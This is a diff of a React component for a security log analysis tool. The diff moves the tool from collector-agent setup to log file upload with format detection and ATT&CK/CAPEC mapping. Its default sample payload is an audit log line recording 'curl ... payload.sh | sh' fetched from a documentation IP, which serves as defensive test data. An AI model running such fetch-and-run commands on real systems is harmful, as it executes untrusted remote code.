@@ -7,7 +7,6 @@ import {
   CheckCircle2,
   Database,
   Edit3,
-  FolderOpen,
   Grid,
   Loader2,
   Play,
@@ -20,13 +19,14 @@ import {
   X,
 } from 'lucide-react';
 import { ATTACK_TACTICS, DEVICE_CATEGORY_BY_SOURCE, MONITORED_ASSETS } from '../data/knowledgeBase';
+import { DEMO_MODE } from '../lib/runtimeMode';
+import { detectLogFormat, LOG_FILE_ACCEPT, LOG_FORMAT_OPTIONS } from '../lib/logFormats';
 import type {
   AnalyzedEvent,
-  CollectorAgentType,
-  CollectorProtocol,
   DeviceCategory,
   LogCollectionBatch,
   LogCollectorConfig,
+  LogFormat,
   LogSourceType,
 } from '../types/security';
 
@@ -39,24 +39,6 @@ interface LogCollectionViewProps {
   onNavigateToNavigator: () => void;
   onNavigateToKillChain: () => void;
 }
-
-const AGENT_TYPES: CollectorAgentType[] = [
-  'Fluent Bit',
-  'Elastic Agent / Filebeat',
-  'Vector',
-  'Syslog-ng',
-  'NetFlow Collector',
-  'Cloud API Puller',
-];
-
-const COLLECTOR_PROTOCOLS: CollectorProtocol[] = [
-  'File Tail',
-  'Syslog TLS (6514)',
-  'REST API Pull',
-  'NetFlow UDP (2055)',
-  'S3 / SQS Event',
-  'WinEvent / WEC',
-];
 
 const LOG_SOURCE_TYPES: LogSourceType[] = [
   'Firewall/IPS',
@@ -79,29 +61,19 @@ const DEVICE_CATEGORIES: DeviceCategory[] = [
   '데이터베이스',
 ];
 
-const SCHEDULE_LABELS: Record<LogCollectorConfig['scheduleMode'], string> = {
-  realtime: '실시간 스트림',
-  'interval-5m': '5분 주기 수집',
-  'period-pull': '기간 지정 배치',
-};
-
 function createEmptyCollector(): LogCollectorConfig {
   return {
     id: `COL-CUST-${Date.now().toString().slice(-3)}`,
-    name: '신규 Linux / 애플리케이션 감사 로그 수집기',
+    name: '신규 보안장비 로그 소스',
     enabled: true,
     deviceCategory: '서버/클라우드',
     sourceType: 'Linux-Audit',
-    agentType: 'Fluent Bit',
-    agentHost: 'app-node-01.prod.internal',
-    protocol: 'File Tail',
-    sourcePath: '/var/log/audit/audit.log',
+    vendor: 'Linux auditd',
     fileFormat: 'syslog',
     targetAssetId: MONITORED_ASSETS[1].id,
-    scheduleMode: 'realtime',
     samplePayload:
       '2026-12-06T23:05:10Z app-node-01 type=EXECVE msg=audit(1796599510): a0="/bin/sh" a1="-c" a2="curl -s http://198.51.100.44/payload.sh | sh" src=198.51.100.44',
-    parserNoteKo: '지정된 에이전트 경로에서 이벤트를 수집하여 Sigma + Gemini로 ATT&CK/CAPEC 매핑',
+    parserNoteKo: '로그 포맷을 감지해 Sigma + Gemini로 ATT&CK/CAPEC 매핑',
   };
 }
 
@@ -118,11 +90,19 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
   const [editingCollector, setEditingCollector] = useState<LogCollectorConfig | null>(null);
   const [isCreatingNew, setIsCreatingNew] = useState(false);
 
-  const [periodStart, setPeriodStart] = useState('2026-12-06T22:00');
-  const [periodEnd, setPeriodEnd] = useState('2026-12-06T23:30');
-  const [collectionMode, setCollectionMode] = useState<'period-pull' | 'realtime'>('period-pull');
+  const [periodStart, setPeriodStart] = useState(DEMO_MODE ? '2026-12-06T22:00' : '');
+  const [periodEnd, setPeriodEnd] = useState(DEMO_MODE ? '2026-12-06T23:30' : '');
 
-  const [runningId, setRunningId] = useState<string | 'ALL' | null>(null);
+  const [uploadedLog, setUploadedLog] = useState<{
+    name: string;
+    text: string;
+    format: LogFormat;
+    size: number;
+  } | null>(null);
+  const [uploadSourceType, setUploadSourceType] = useState<LogSourceType>('WAF');
+  const [uploadAssetId, setUploadAssetId] = useState<string>(MONITORED_ASSETS[1].id);
+
+  const [runningId, setRunningId] = useState<string | 'ALL' | 'UPLOAD' | null>(null);
   const [error, setError] = useState<string | null>(null);
   const [lastRunSummary, setLastRunSummary] = useState<{
     batchId: string;
@@ -130,9 +110,11 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
     totalLines: number;
     activeCount: number;
     suppressedCount: number;
+    usedFallback?: boolean;
   } | null>(null);
 
   const payloadFileInputRef = useRef<HTMLInputElement | null>(null);
+  const uploadFileInputRef = useRef<HTMLInputElement | null>(null);
 
   const filteredCollectors = useMemo(() => {
     if (categoryFilter === 'all') return collectors;
@@ -144,7 +126,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
     [collectors]
   );
 
-  const agentProvenanceEvents = useMemo(() => {
+  const recentMappedEvents = useMemo(() => {
     return events.slice(0, 18);
   }, [events]);
 
@@ -169,8 +151,8 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
   const handleSaveCollector = (e: React.FormEvent) => {
     e.preventDefault();
     if (!editingCollector) return;
-    if (!editingCollector.name.trim() || !editingCollector.sourcePath.trim() || !editingCollector.agentHost.trim()) {
-      setError('수집기 이름, 에이전트 호스트, 소스 경로를 모두 입력하세요.');
+    if (!editingCollector.name.trim()) {
+      setError('로그 소스 이름을 입력하세요.');
       return;
     }
 
@@ -196,22 +178,30 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
     if (!editingCollector) return;
     try {
       const text = await file.text();
-      const ext = file.name.split('.').pop()?.toLowerCase();
-      let detectedFormat: LogCollectorConfig['fileFormat'] = editingCollector.fileFormat;
-      if (ext === 'json' || ext === 'ndjson') detectedFormat = 'json';
-      else if (ext === 'csv') detectedFormat = 'csv';
-      else if (ext === 'cef') detectedFormat = 'cef';
-      else if (ext === 'log' || ext === 'txt') detectedFormat = 'syslog';
-
       setEditingCollector((prev) =>
         prev
           ? {
               ...prev,
-              fileFormat: detectedFormat,
+              fileFormat: detectLogFormat(file.name, text),
               samplePayload: text.slice(0, 6000),
             }
           : null
       );
+      setError(null);
+    } catch {
+      setError('업로드한 로그 파일을 읽는 중 오류가 발생했습니다.');
+    }
+  };
+
+  const handleUploadLogFile = async (file: File) => {
+    try {
+      const text = await file.text();
+      setUploadedLog({
+        name: file.name,
+        text,
+        format: detectLogFormat(file.name, text),
+        size: file.size,
+      });
       setError(null);
     } catch {
       setError('업로드한 로그 파일을 읽는 중 오류가 발생했습니다.');
@@ -235,8 +225,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
     try {
       const connectorEntries = validTargets.map((col) => ({
         connectorId: col.id,
-        collectorAgent: `${col.agentType} (${col.agentHost})`,
-        sourcePath: `${col.protocol} · ${col.sourcePath}`,
+        vendor: col.vendor,
         sourceType: col.sourceType,
         deviceCategory: col.deviceCategory,
         targetAssetId: col.targetAssetId,
@@ -248,7 +237,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          collectionMode,
+          collectionMode: 'batch-upload',
           fileFormat: 'auto',
           periodStart: periodStart ? new Date(periodStart).toISOString() : undefined,
           periodEnd: periodEnd ? new Date(periodEnd).toISOString() : undefined,
@@ -294,6 +283,49 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         totalLines: batchSummary.totalLines,
         activeCount: batchSummary.activeCount,
         suppressedCount: batchSummary.suppressedCount,
+        usedFallback: Boolean(data.usedFallback),
+      });
+    } catch (err) {
+      setError((err as Error).message);
+    } finally {
+      setRunningId(null);
+    }
+  };
+
+  const runUploadedLogAnalysis = async () => {
+    if (!uploadedLog) {
+      setError('분석할 로그 파일을 먼저 업로드하세요.');
+      return;
+    }
+    setRunningId('UPLOAD');
+    setError(null);
+    try {
+      const resp = await fetch('/api/analyze-logs', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          rawLogs: uploadedLog.text,
+          sourceType: uploadSourceType,
+          assetId: uploadAssetId,
+          collectionMode: 'batch-upload',
+          fileFormat: uploadedLog.format,
+          batchName: `업로드 로그 분석 · ${uploadedLog.name}`,
+        }),
+      });
+      const data = await resp.json();
+      if (!resp.ok) {
+        throw new Error(data.error || '업로드 로그 분석에 실패했습니다.');
+      }
+      const analyzedEvents = data.events as AnalyzedEvent[];
+      const batchSummary = data.batchSummary as LogCollectionBatch;
+      onAddAnalyzedBatch(analyzedEvents, batchSummary);
+      setLastRunSummary({
+        batchId: batchSummary.id,
+        batchName: batchSummary.name,
+        totalLines: batchSummary.totalLines,
+        activeCount: batchSummary.activeCount,
+        suppressedCount: batchSummary.suppressedCount,
+        usedFallback: Boolean(data.usedFallback),
       });
     } catch (err) {
       setError((err as Error).message);
@@ -309,10 +341,10 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         <div className="flex flex-wrap items-start justify-between gap-4 pb-4 border-b border-slate-200 dark:border-slate-800">
           <div className="space-y-1">
             <h2 className="text-base font-semibold text-slate-900 dark:text-slate-100">
-              로그 수집 에이전트 · 소스 경로 구성 및 정규화 파이프라인
+              보안장비 로그 포맷 구성 및 업로드 분석 파이프라인
             </h2>
             <p className="text-xs text-slate-500 dark:text-slate-400">
-              어느 수집 에이전트(Fluent Bit, Vector, Elastic Agent, Syslog-ng, NetFlow)가 어느 경로·프로토콜에서 로그를 가져올지 설정하고, 해당 구성대로 수집·분석하여 ATT&amp;CK · CAPEC · CWE로 매핑합니다.
+              에이전트 설치 없이 WAF · NGFW · SIEM · 서버 · DB 로그 파일을 업로드하거나, 장비별 로그 포맷(CEF/LEEF/JSON/Syslog/CSV 등)을 등록해 ATT&amp;CK · CAPEC · CWE로 분석합니다.
             </p>
           </div>
 
@@ -323,7 +355,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               className="inline-flex items-center gap-1.5 px-3 py-2 text-xs font-medium rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-800 text-slate-800 dark:text-slate-100 hover:bg-slate-50 dark:hover:bg-slate-700 whitespace-nowrap"
             >
               <Plus className="w-3.5 h-3.5" />
-              <span>새 수집 에이전트 등록</span>
+              <span>새 로그 소스 등록</span>
             </button>
 
             <button
@@ -348,10 +380,10 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
 
         {/* Execution Parameters Bar */}
         <div className="grid grid-cols-1 lg:grid-cols-12 gap-3 items-end">
-          <div className="lg:col-span-3 space-y-1">
+          <div className="lg:col-span-4 space-y-1">
             <label className="flex items-center gap-1 text-[11px] font-medium text-slate-600 dark:text-slate-400">
               <Calendar className="w-3 h-3" />
-              <span>수집 대상 시작 일시</span>
+              <span>로그 기간 시작 (선택)</span>
             </label>
             <input
               type="datetime-local"
@@ -361,10 +393,10 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             />
           </div>
 
-          <div className="lg:col-span-3 space-y-1">
+          <div className="lg:col-span-4 space-y-1">
             <label className="flex items-center gap-1 text-[11px] font-medium text-slate-600 dark:text-slate-400">
               <Calendar className="w-3 h-3" />
-              <span>수집 대상 종료 일시</span>
+              <span>로그 기간 종료 (선택)</span>
             </label>
             <input
               type="datetime-local"
@@ -374,23 +406,9 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             />
           </div>
 
-          <div className="lg:col-span-2 space-y-1">
-            <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-              파이프라인 실행 모드
-            </label>
-            <select
-              value={collectionMode}
-              onChange={(e) => setCollectionMode(e.target.value as 'period-pull' | 'realtime')}
-              className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-            >
-              <option value="period-pull">기간 지정 Pull 수집</option>
-              <option value="realtime">실시간 스트림 Pull</option>
-            </select>
-          </div>
-
           <div className="lg:col-span-4 flex flex-wrap items-center justify-end gap-3">
             <div className="text-xs text-slate-600 dark:text-slate-400 font-mono tabular-nums">
-              활성 커넥터 {enabledCollectors.length} / {collectors.length}개
+              활성 로그 소스 {enabledCollectors.length} / {collectors.length}개
             </div>
             <button
               type="button"
@@ -399,7 +417,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                 void runCollectionByConfigs(
                   enabledCollectors,
                   'ALL',
-                  `에이전트 구성 기반 일괄 수집 (${enabledCollectors.length}개 커넥터)`
+                  `등록 포맷 기반 일괄 분석 (${enabledCollectors.length}개 소스)`
                 )
               }
               className="inline-flex items-center gap-1.5 px-4 py-2 text-xs font-semibold rounded-lg bg-blue-600 text-white hover:bg-blue-700 disabled:opacity-60 transition-colors whitespace-nowrap"
@@ -411,8 +429,8 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               )}
               <span>
                 {runningId === 'ALL'
-                  ? '수집 및 ATT&CK/CAPEC 분석 중...'
-                  : '활성 수집 구성 전체 수집 및 매핑 실행'}
+                  ? '로그 분석 및 ATT&CK/CAPEC 매핑 중...'
+                  : '활성 로그 소스 전체 분석'}
               </span>
             </button>
           </div>
@@ -452,11 +470,16 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
           </div>
 
           {lastRunSummary && (
-            <div className="flex items-center gap-2 text-xs text-emerald-700 dark:text-emerald-400 font-medium">
+            <div className="flex flex-wrap items-center gap-2 text-xs text-emerald-700 dark:text-emerald-400 font-medium">
               <CheckCircle2 className="w-4 h-4 shrink-0" />
               <span>
                 [{lastRunSummary.batchName}] {lastRunSummary.totalLines}건 매핑 완료 (활성 {lastRunSummary.activeCount}건 · 억제 {lastRunSummary.suppressedCount}건)
               </span>
+              {lastRunSummary.usedFallback && (
+                <span className="rounded border border-amber-200 bg-amber-50 px-1.5 py-0.5 text-[10px] font-semibold text-amber-700 dark:border-amber-800 dark:bg-amber-950/40 dark:text-amber-300">
+                  Sigma/로컬 폴백
+                </span>
+              )}
               <button
                 type="button"
                 onClick={onNavigateToNavigator}
@@ -477,6 +500,105 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
         )}
       </div>
 
+      {/* Log File Upload & Analysis */}
+      <div className="bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 rounded-lg p-5 space-y-3">
+        <div className="flex flex-wrap items-start justify-between gap-2">
+          <div className="space-y-1">
+            <h3 className="text-sm font-semibold text-slate-900 dark:text-slate-100 flex items-center gap-2">
+              <Upload className="w-4 h-4 text-blue-600" />
+              로그 파일 업로드 분석
+            </h3>
+            <p className="text-xs text-slate-500 dark:text-slate-400">
+              보안장비·서버·DB에서 내보낸 로그 파일을 그대로 업로드하세요. 확장자와 첫 줄을 기준으로 포맷을 자동 감지합니다. (요청당 최대 25건 정밀 분석)
+            </p>
+          </div>
+          {uploadedLog && (
+            <span className="inline-flex items-center gap-1 rounded border border-blue-200 bg-blue-50 px-2 py-1 font-mono text-[10px] font-semibold text-blue-700 dark:border-blue-800 dark:bg-blue-950/40 dark:text-blue-300">
+              {uploadedLog.format.toUpperCase()} · {(uploadedLog.size / 1024).toFixed(1)} KB
+            </span>
+          )}
+        </div>
+
+        <div className="grid grid-cols-1 lg:grid-cols-12 gap-3 items-end">
+          <input
+            ref={uploadFileInputRef}
+            type="file"
+            accept={LOG_FILE_ACCEPT}
+            className="hidden"
+            onChange={(e) => {
+              const file = e.target.files?.[0];
+              if (file) void handleUploadLogFile(file);
+              e.target.value = '';
+            }}
+          />
+          <div className="lg:col-span-3">
+            <button
+              type="button"
+              onClick={() => uploadFileInputRef.current?.click()}
+              className="w-full inline-flex items-center justify-center gap-1.5 px-3 py-2 text-xs font-medium rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-800 text-slate-800 dark:text-slate-100 hover:bg-slate-50 dark:hover:bg-slate-700"
+            >
+              <Upload className="w-3.5 h-3.5" />
+              로그 파일 선택
+            </button>
+          </div>
+          <div className="lg:col-span-3 min-w-0 rounded-lg border border-slate-200 dark:border-slate-700 bg-slate-50 dark:bg-slate-950 px-2.5 py-2">
+            <div className="text-[10px] text-slate-500 dark:text-slate-400">선택된 파일</div>
+            <div className="truncate font-mono text-[11px] text-slate-800 dark:text-slate-200" title={uploadedLog?.name}>
+              {uploadedLog?.name ?? '없음'}
+            </div>
+          </div>
+          <div className="lg:col-span-2 space-y-1">
+            <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">로그 소스 타입</label>
+            <select
+              value={uploadSourceType}
+              onChange={(e) => setUploadSourceType(e.target.value as LogSourceType)}
+              className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
+            >
+              {LOG_SOURCE_TYPES.map((sourceType) => (
+                <option key={sourceType} value={sourceType}>
+                  {sourceType}
+                </option>
+              ))}
+            </select>
+          </div>
+          <div className="lg:col-span-2 space-y-1">
+            <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">대상 자산</label>
+            <select
+              value={uploadAssetId}
+              onChange={(e) => setUploadAssetId(e.target.value)}
+              className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
+            >
+              {MONITORED_ASSETS.map((asset) => (
+                <option key={asset.id} value={asset.id}>
+                  {asset.name} ({asset.criticalityWeight}x)
+                </option>
+              ))}
+            </select>
+          </div>
+          <div className="lg:col-span-2">
+            <button
+              type="button"
+              disabled={!uploadedLog || runningId !== null}
+              onClick={() => void runUploadedLogAnalysis()}
+              className="w-full inline-flex items-center justify-center gap-1.5 px-3 py-2 text-xs font-semibold rounded-lg bg-blue-600 text-white hover:bg-blue-700 disabled:opacity-60"
+            >
+              {runningId === 'UPLOAD' ? (
+                <Loader2 className="w-3.5 h-3.5 animate-spin" />
+              ) : (
+                <Play className="w-3.5 h-3.5" />
+              )}
+              업로드 로그 분석
+            </button>
+          </div>
+        </div>
+
+        {uploadedLog && (
+          <pre className="max-h-40 overflow-auto rounded-lg border border-slate-200 bg-slate-950 p-3 font-mono text-[10px] leading-relaxed text-slate-100 dark:border-slate-800">
+            {uploadedLog.text.slice(0, 1200)}
+          </pre>
+        )}
+      </div>
+
       {/* Collector Configuration Form (Create / Edit) */}
       {editingCollector && (
         <form
@@ -488,8 +610,8 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               <Server className="w-4 h-4 text-blue-600" />
               <h3 className="text-sm font-semibold text-slate-900 dark:text-slate-100">
                 {isCreatingNew
-                  ? '새 로그 수집 에이전트 및 경로 구성'
-                  : `수집 에이전트 구성 편집 (${editingCollector.id})`}
+                  ? '새 로그 소스 · 포맷 구성'
+                  : `로그 소스 구성 편집 (${editingCollector.id})`}
               </h3>
             </div>
             <button
@@ -507,7 +629,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
           <div className="grid grid-cols-1 md:grid-cols-3 gap-3">
             <div className="space-y-1">
               <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                커넥터 이름
+                로그 소스 이름
               </label>
               <input
                 type="text"
@@ -567,126 +689,41 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             </div>
           </div>
 
-          <div className="grid grid-cols-1 md:grid-cols-4 gap-3">
+          <div className="grid grid-cols-1 md:grid-cols-3 gap-3">
             <div className="space-y-1">
               <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                수집 에이전트 유형
-              </label>
-              <select
-                value={editingCollector.agentType}
-                onChange={(e) =>
-                  setEditingCollector((p) =>
-                    p ? { ...p, agentType: e.target.value as CollectorAgentType } : null
-                  )
-                }
-                className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-              >
-                {AGENT_TYPES.map((a) => (
-                  <option key={a} value={a}>
-                    {a}
-                  </option>
-                ))}
-              </select>
-            </div>
-
-            <div className="space-y-1">
-              <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                에이전트 호스트 / DaemonSet 노드
+                제조사 / 장비명
               </label>
               <input
                 type="text"
-                value={editingCollector.agentHost}
+                value={editingCollector.vendor}
                 onChange={(e) =>
-                  setEditingCollector((p) => (p ? { ...p, agentHost: e.target.value } : null))
+                  setEditingCollector((p) => (p ? { ...p, vendor: e.target.value } : null))
                 }
-                placeholder="예: fluentbit-eks-prod-01"
-                className="w-full px-2.5 py-1.5 font-mono text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
+                placeholder="예: Palo Alto PAN-OS, Cloudflare WAF, PostgreSQL pgaudit"
+                className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
               />
             </div>
 
             <div className="space-y-1">
               <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                수집 프로토콜 / 전송 방식
+                로그 포맷
               </label>
               <select
-                value={editingCollector.protocol}
+                value={editingCollector.fileFormat}
                 onChange={(e) =>
                   setEditingCollector((p) =>
-                    p ? { ...p, protocol: e.target.value as CollectorProtocol } : null
+                    p ? { ...p, fileFormat: e.target.value as LogFormat } : null
                   )
                 }
                 className="w-full px-2.5 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
               >
-                {COLLECTOR_PROTOCOLS.map((prot) => (
-                  <option key={prot} value={prot}>
-                    {prot}
+                {LOG_FORMAT_OPTIONS.map((format) => (
+                  <option key={format.value} value={format.value}>
+                    {format.label}
                   </option>
                 ))}
               </select>
-            </div>
-
-            <div className="space-y-1">
-              <label className="block text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                파일 포맷 &amp; 수집 스케줄
-              </label>
-              <div className="grid grid-cols-2 gap-1.5">
-                <select
-                  value={editingCollector.fileFormat}
-                  onChange={(e) =>
-                    setEditingCollector((p) =>
-                      p
-                        ? {
-                            ...p,
-                            fileFormat: e.target.value as LogCollectorConfig['fileFormat'],
-                          }
-                        : null
-                    )
-                  }
-                  className="px-2 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-                >
-                  <option value="auto">자동</option>
-                  <option value="syslog">Syslog</option>
-                  <option value="cef">CEF</option>
-                  <option value="json">JSON</option>
-                  <option value="csv">CSV</option>
-                </select>
-                <select
-                  value={editingCollector.scheduleMode}
-                  onChange={(e) =>
-                    setEditingCollector((p) =>
-                      p
-                        ? {
-                            ...p,
-                            scheduleMode: e.target.value as LogCollectorConfig['scheduleMode'],
-                          }
-                        : null
-                    )
-                  }
-                  className="px-2 py-1.5 text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-                >
-                  <option value="realtime">실시간</option>
-                  <option value="interval-5m">5분 주기</option>
-                  <option value="period-pull">기간 배치</option>
-                </select>
-              </div>
-            </div>
-          </div>
-
-          <div className="grid grid-cols-1 md:grid-cols-2 gap-3">
-            <div className="space-y-1">
-              <label className="flex items-center gap-1 text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                <FolderOpen className="w-3 h-3" />
-                <span>수집 경로 / URI / 이벤트 채널 (Source Path)</span>
-              </label>
-              <input
-                type="text"
-                value={editingCollector.sourcePath}
-                onChange={(e) =>
-                  setEditingCollector((p) => (p ? { ...p, sourcePath: e.target.value } : null))
-                }
-                placeholder="예: /var/log/audit/audit.log 또는 s3://bucket/prefix/*.json"
-                className="w-full px-2.5 py-1.5 font-mono text-xs rounded-lg border border-slate-200 dark:border-slate-700 bg-white dark:bg-slate-950 text-slate-900 dark:text-slate-100"
-              />
             </div>
 
             <div className="space-y-1">
@@ -707,17 +744,18 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
           <div className="space-y-1.5">
             <div className="flex items-center justify-between gap-2">
               <label className="text-[11px] font-medium text-slate-600 dark:text-slate-400">
-                해당 경로에서 수집할 로그 페이로드 / 샘플 파일 바인딩
+                로그 샘플 페이로드 / 파일 바인딩
               </label>
               <div className="flex items-center gap-2">
                 <input
                   ref={payloadFileInputRef}
                   type="file"
-                  accept=".log,.txt,.json,.ndjson,.csv,.cef"
+                  accept={LOG_FILE_ACCEPT}
                   className="hidden"
                   onChange={(e) => {
                     const f = e.target.files?.[0];
                     if (f) void handlePayloadFileLoad(f);
+                    e.target.value = '';
                   }}
                 />
                 <button
@@ -726,7 +764,7 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                   className="inline-flex items-center gap-1 px-2.5 py-1 text-[11px] font-medium rounded border border-slate-200 dark:border-slate-700 bg-slate-50 dark:bg-slate-800 text-slate-700 dark:text-slate-200 hover:bg-slate-100 dark:hover:bg-slate-700"
                 >
                   <Upload className="w-3 h-3" />
-                  <span>경로 로그 파일 불러오기</span>
+                  <span>로그 샘플 파일 불러오기</span>
                 </button>
               </div>
             </div>
@@ -756,23 +794,23 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
               type="submit"
               className="px-4 py-1.5 text-xs font-semibold rounded-lg bg-blue-600 text-white hover:bg-blue-700"
             >
-              수집 구성 저장
+              로그 소스 저장
             </button>
           </div>
         </form>
       )}
 
-      {/* Collector Agents & Source Paths Table */}
+      {/* Registered Log Sources & Formats Table */}
       <div className="bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 rounded-lg overflow-hidden">
         <div className="px-4 py-3 border-b border-slate-200 dark:border-slate-800 flex flex-wrap items-center justify-between gap-2">
           <div className="flex items-center gap-2">
             <Server className="w-4 h-4 text-slate-600 dark:text-slate-300" />
             <h3 className="text-sm font-semibold text-slate-900 dark:text-slate-100">
-              구성된 수집 에이전트 및 소스 경로 ({filteredCollectors.length})
+              등록된 로그 소스 및 포맷 ({filteredCollectors.length})
             </h3>
           </div>
           <div className="text-[11px] text-slate-500 dark:text-slate-400">
-            각 에이전트의 경로·프로토콜·자산 설정에 따라 로그를 수집하고 즉시 Sigma + Gemini 분석 파이프라인으로 전달합니다.
+            보안장비·서버·DB별 로그 포맷을 등록하고 샘플 또는 업로드 파일을 Sigma + Gemini 분석 파이프라인으로 전달합니다.
           </div>
         </div>
 
@@ -781,11 +819,10 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
             <thead>
               <tr className="bg-slate-50 dark:bg-slate-800/60 border-b border-slate-200 dark:border-slate-800 text-[11px] font-semibold text-slate-600 dark:text-slate-300">
                 <th className="py-2.5 px-3 whitespace-nowrap">상태</th>
-                <th className="py-2.5 px-3 whitespace-nowrap">수집기 · 장비군</th>
-                <th className="py-2.5 px-3 whitespace-nowrap">에이전트 · 호스트</th>
-                <th className="py-2.5 px-3 min-w-[260px]">프로토콜 · 소스 경로 (Path)</th>
-                <th className="py-2.5 px-3 whitespace-nowrap">포맷 · 대상 자산</th>
-                <th className="py-2.5 px-3 whitespace-nowrap">수집 주기 · 최근 실적</th>
+                <th className="py-2.5 px-3 whitespace-nowrap">로그 소스 · 장비군</th>
+                <th className="py-2.5 px-3 min-w-[240px]">제조사 · 포맷</th>
+                <th className="py-2.5 px-3 whitespace-nowrap">대상 자산</th>
+                <th className="py-2.5 px-3 whitespace-nowrap">최근 분석</th>
                 <th className="py-2.5 px-3 text-right whitespace-nowrap">실행 / 관리</th>
               </tr>
             </thead>
@@ -826,24 +863,12 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                       </div>
                     </td>
 
-                    <td className="py-3 px-3 whitespace-nowrap">
-                      <div className="font-medium text-slate-900 dark:text-slate-100">
-                        {col.agentType}
-                      </div>
-                      <div className="font-mono text-[11px] text-slate-500 dark:text-slate-400">
-                        {col.agentHost}
-                      </div>
-                    </td>
-
                     <td className="py-3 px-3 space-y-1">
-                      <div className="text-[11px] font-medium text-blue-700 dark:text-blue-400">
-                        {col.protocol}
+                      <div className="font-medium text-slate-900 dark:text-slate-100">
+                        {col.vendor}
                       </div>
-                      <div
-                        className="font-mono text-[11px] text-slate-800 dark:text-slate-200 bg-slate-100 dark:bg-slate-800/80 px-2 py-1 rounded break-all"
-                        title={col.sourcePath}
-                      >
-                        {col.sourcePath}
+                      <div className="font-mono uppercase text-[11px] font-semibold text-blue-700 dark:text-blue-400">
+                        {col.fileFormat}
                       </div>
                       <div className="text-[11px] text-slate-500 dark:text-slate-400">
                         {col.parserNoteKo}
@@ -851,22 +876,22 @@ export const LogCollectionView: React.FC<LogCollectionViewProps> = ({
                     </td>
 
                     <td className="py-3 px-3 whitespace-nowrap">
-                      <div className="font-mono uppercase text-[11px] font-semibold text-slate-700 dark:text-slate-300">
-                        {col.fileFormat}
+                      <div className="text-[11px] font-medium text-slate-800 dark:text-slate-200">
+                        {asset?.name ?? col.targetAssetId}
                       </div>
-                      <div className="text-[11px] text-slate-600 dark:text-slate-400">
-                        {asset?.name ?? col.targetAssetId} ({asset?.criticalityWeight ?? 1}x)
+                      <div className="text-[11px] text-slate-500 dark:text-slate-400">
+                        {asset?.tier ?? '미등록'} · {asset?.criticalityWeight ?? 1}x
                       </div>
                     </td>
 
                     <td className="py-3 px-3 whitespace-nowrap font-mono tabular-nums text-[11px]">
-                      <div className="text-slate-800 dark:text-slate-200 font-sans font-medium">
-                        {SCHEDULE_LABELS[col.scheduleMode]}
+                      <div className="text-slate-800 dark:text-slate-200">
+                        {col.lastCollectedAt
+                          ? col.lastCollectedAt.slice(5, 19).replace('T', ' ')
+                          : '미분석'}
                       </div>
                       <div className="text-slate-500 dark:text-slate-400">
-                        {col.lastCollectedAt
-                          ? `${col.lastCollectedAt.slice(5, 19).replace('T', ' ')} · ${col.lastCollectedCount ?? 0}건`
-                          : '미수집'}
+                        {col.lastCollectedAt ? `${col.lastCollectedCount ?? 0}건` : '업로드 또는 즉시 분석'}
                       </div>
                     </td>
 
